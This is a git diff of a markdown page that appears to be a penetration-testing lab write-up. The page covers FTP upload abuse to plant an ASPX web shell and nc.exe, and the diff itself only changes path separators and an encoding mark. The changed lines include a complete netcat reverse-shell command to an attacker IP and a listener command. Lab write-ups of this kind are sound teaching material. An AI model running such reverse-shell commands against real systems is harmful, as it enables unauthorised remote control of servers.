@@ -1,4 +1,4 @@
----
+﻿---
 icon: folder-open
 description: FTP file upload abuse with an ASPX web shell and nc.exe reverse shell.
 layout:
@@ -55,7 +55,7 @@ put nc.exe
 From the web shell, locate **`nc.exe`** on the target server:
 
 ```powershell
-dir /s C:\nc.exe
+dir /s C:/nc.exe
 ```
 
 ### **Set up the reverse shell**
@@ -73,7 +73,7 @@ rlwrap nc -nvlp 443
 From the target machine, execute the following command through the web shell:
 
 ```powershell
-C:\inetpub\wwwroot\nc.exe -e cmd 10.10.14.26 443
+C:/inetpub/wwwroot/nc.exe -e cmd 10.10.14.26 443
 ```
 
 <figure><img src="../../.gitbook/assets/image (2518).png" alt=""><figcaption></figcaption></figure>
